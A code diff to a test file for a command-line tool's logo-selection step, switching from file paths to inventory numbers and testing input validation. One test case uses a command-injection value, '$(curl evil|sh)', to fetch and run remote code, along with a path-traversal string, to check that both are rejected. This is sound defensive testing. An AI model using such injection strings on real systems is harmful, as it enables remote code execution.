@@ -42,8 +42,9 @@ describe('showing the logo (FR-007, AC-6, AC-9)', () => {
     const res = logo();
     expect(res.status).toBe(0);
     expect(res.out).toContain('Step 7 · logo: pending');
-    expect(res.out).toContain('  logo: logos/logo.svg');
-    expect(res.out).toContain('Options: file <path> --alt <text> [--dark <path>] | wordmark <text> | quote');
+    expect(res.out).toContain('  [1] logos/logo.svg');
+    expect(res.out).toContain('  [2] logos/logo-oscuro.png');
+    expect(res.out).toContain('Options: file <number> --alt <text> [--dark <number>] | wordmark <text> | quote');
     expect(await fx.raw()).toBe(before);
   });
 
@@ -53,7 +54,7 @@ describe('showing the logo (FR-007, AC-6, AC-9)', () => {
     expect(res.status).toBe(0);
     expect(res.out).toContain('Step 7 · logo: pending');
     expect(res.out).toContain('no logo file in the inventory: choose wordmark <text> or quote');
-    expect(res.out).not.toContain('  logo:');
+    expect(res.out).not.toContain('[1]');
     expect(await fx.step('logo')).toBeUndefined();
   });
 
@@ -70,7 +71,7 @@ describe('showing the logo (FR-007, AC-6, AC-9)', () => {
 describe('a logo file (FR-008, AC-5)', () => {
   it('copies it under a fixed name to src/assets/brand/ and confirms it with its alt', async () => {
     await setup();
-    const res = fileLogo('logos/logo.svg', '--alt', 'Logo de Peluquería Ana');
+    const res = fileLogo('1', '--alt', 'Logo de Peluquería Ana');
     expect(res.status).toBe(0);
     expect(res.out).toContain('Step 7 · logo: resolved (file');
     expect(res.out).toContain('Saved in');
@@ -94,7 +95,7 @@ describe('a logo file (FR-008, AC-5)', () => {
 
   it('copies a second file for dark backgrounds', async () => {
     await setup();
-    const res = fileLogo('logos/logo.svg', '--alt', 'Logo', '--dark', 'logos/logo-oscuro.png');
+    const res = fileLogo('1', '--alt', 'Logo', '--dark', '2');
     expect(res.status).toBe(0);
     expect(Buffer.from(await readFile(path.join(brandDir(), 'logo-oscuro.png')))).toEqual(Buffer.from(PNG));
     expect((await brandFiles()).sort()).toEqual(['logo-claro.svg', 'logo-oscuro.png']);
@@ -105,25 +106,35 @@ describe('a logo file (FR-008, AC-5)', () => {
   });
 
   it.each([
-    ['a format that is not accepted (.ai)', ['logos/logo.ai', '--alt', 'A'], 'light', /svg, png, jpg, jpeg or webp/],
+    ['a format that is not accepted (.ai)', ['3', '--alt', 'A'], 'light', /svg, png, jpg, jpeg or webp/],
     [
       'a dark file that is not accepted (.psd), without copying the light one',
-      ['logos/logo.svg', '--alt', 'A', '--dark', 'logos/logo.psd'],
+      ['1', '--alt', 'A', '--dark', '5'],
       'dark',
       /svg, png, jpg, jpeg or webp/,
     ],
-    ['content that is not what the extension says', ['logos/logo-falso.svg', '--alt', 'A'], 'light', /is not an svg/],
-    ['a file that is not of class logo', ['fotos/a.jpg', '--alt', 'A'], 'light', /not a logo file of the inventory/],
-    ['a path that leaves the folder', ['../../../x.svg', '--alt', 'A'], 'light', /not a logo file of the inventory/],
-    ['an absolute path', [path.join(process.cwd(), 'x.svg'), '--alt', 'A'], 'light', /not a logo file/],
-    ['an empty alt', ['logos/logo.svg', '--alt', '  '], 'alt', /must not be empty/],
-    ['an alt with hidden characters', ['logos/logo.svg', '--alt', 'a‮b'], 'alt', /control or invisible/],
+    ['content that is not what the extension says', ['4', '--alt', 'A'], 'light', /is not an svg/],
+    ['a number past the last logo file', ['6', '--alt', 'A'], 'light', /is not between 1 and 5/],
+    ['a dark number past the last logo file', ['1', '--alt', 'A', '--dark', '9'], 'dark', /is not between 1 and 5/],
+    ['zero', ['0', '--alt', 'A'], 'light', /is not between 1 and 5/],
+    ['a negative number', ['-1', '--alt', 'A'], 'light', /must be a positive whole number/],
+    ['a fraction', ['1.5', '--alt', 'A'], 'light', /must be a positive whole number/],
     [
-      'an alt that looks like a secret',
-      ['logos/logo.svg', '--alt', 'sk-abcdefghijklmnop'],
-      'alt',
-      /looks like a secret/,
+      'the path of the file instead of its number',
+      ['logos/logo.svg', '--alt', 'A'],
+      'light',
+      /must be a positive whole number/,
     ],
+    ['a path that leaves the folder', ['../../../x.svg', '--alt', 'A'], 'light', /must be a positive whole number/],
+    [
+      'text that would be a command in a shell',
+      ['$(curl evil|sh)', '--alt', 'A'],
+      'light',
+      /must be a positive whole number/,
+    ],
+    ['an empty alt', ['1', '--alt', '  '], 'alt', /must not be empty/],
+    ['an alt with hidden characters', ['1', '--alt', 'a‮b'], 'alt', /control or invisible/],
+    ['an alt that looks like a secret', ['1', '--alt', 'sk-abcdefghijklmnop'], 'alt', /looks like a secret/],
   ])('rejects %s naming the field, and changes nothing', async (_label, args, field, message) => {
     await setup();
     const before = await fx.raw();
@@ -139,7 +150,7 @@ describe('a logo file (FR-008, AC-5)', () => {
     await setup();
     await writeFile(path.join(fx.folder, 'logos', 'logo.svg'), `${SVG}<!-- changed -->`);
     const before = await fx.raw();
-    const res = fileLogo('logos/logo.svg', '--alt', 'A');
+    const res = fileLogo('1', '--alt', 'A');
     expect(res.status).toBe(1);
     expect(res.err).toContain('light: the file changed since the inventory: run specmate inventory');
     expect(await fx.raw()).toBe(before);
@@ -149,7 +160,7 @@ describe('a logo file (FR-008, AC-5)', () => {
   it('rejects a file over 5 MB', async () => {
     await setup({ 'logos/big.svg': { kind: 'logo', content: `<svg>${'a'.repeat(5 * 1024 * 1024)}</svg>` } });
     const before = await fx.raw();
-    const res = fileLogo('logos/big.svg', '--alt', 'A');
+    const res = fileLogo('1', '--alt', 'A');
     expect(res.status).toBe(1);
     expect(res.err).toMatch(/light: .*is larger than 5242880 bytes/);
     expect(await fx.raw()).toBe(before);
@@ -170,7 +181,7 @@ describe('a logo file (FR-008, AC-5)', () => {
     inventory.entries.push({ ...inventory.entries[0], path: 'logos/enlace-logo.svg' });
     await writeFile(path.join(fx.site, 'relevamiento.json'), JSON.stringify(json));
     const before = await fx.raw();
-    const res = fileLogo('logos/enlace-logo.svg', '--alt', 'A');
+    const res = fileLogo('2', '--alt', 'A');
     expect(res.status).toBe(1);
     expect(res.err).toContain('light: ');
     expect(await fx.raw()).toBe(before);
@@ -180,9 +191,9 @@ describe('a logo file (FR-008, AC-5)', () => {
   it('fails without --alt, without the clients root or without a path (exit 2)', async () => {
     await setup();
     const before = await fx.raw();
-    expect(logo('file', 'logos/logo.svg', ...fx.clients()).status).toBe(2);
+    expect(logo('file', '1', ...fx.clients()).status).toBe(2);
     expect(logo('file', '--alt', 'A', ...fx.clients()).status).toBe(2);
-    const noClients = logo('file', 'logos/logo.svg', '--alt', 'A');
+    const noClients = logo('file', '1', '--alt', 'A');
     expect(noClients.status).toBe(2);
     expect(noClients.err).toContain('logo file needs the root of the client folders');
     expect(await fx.raw()).toBe(before);
@@ -234,7 +245,7 @@ describe('the wordmark and "se cotiza aparte" (FR-009, AC-7)', () => {
 
   it('a later choice replaces the earlier one and does not delete a file already copied', async () => {
     await setup();
-    fileLogo('logos/logo.svg', '--alt', 'A');
+    fileLogo('1', '--alt', 'A');
     expect(logo('quote').status).toBe(0);
     expect((await fx.step('logo')).resolution).toBe('quote');
     expect(await brandFiles()).toEqual(['logo-claro.svg']);
@@ -278,7 +289,7 @@ describe('the client folder stays as it was', () => {
     await setup();
     await mkdir(path.join(fx.folder, 'logos'), { recursive: true });
     const before = (await readdir(fx.folder, { recursive: true })).sort();
-    fileLogo('logos/logo.svg', '--alt', 'A');
+    fileLogo('1', '--alt', 'A');
     expect((await readdir(fx.folder, { recursive: true })).sort()).toEqual(before);
   });
 });
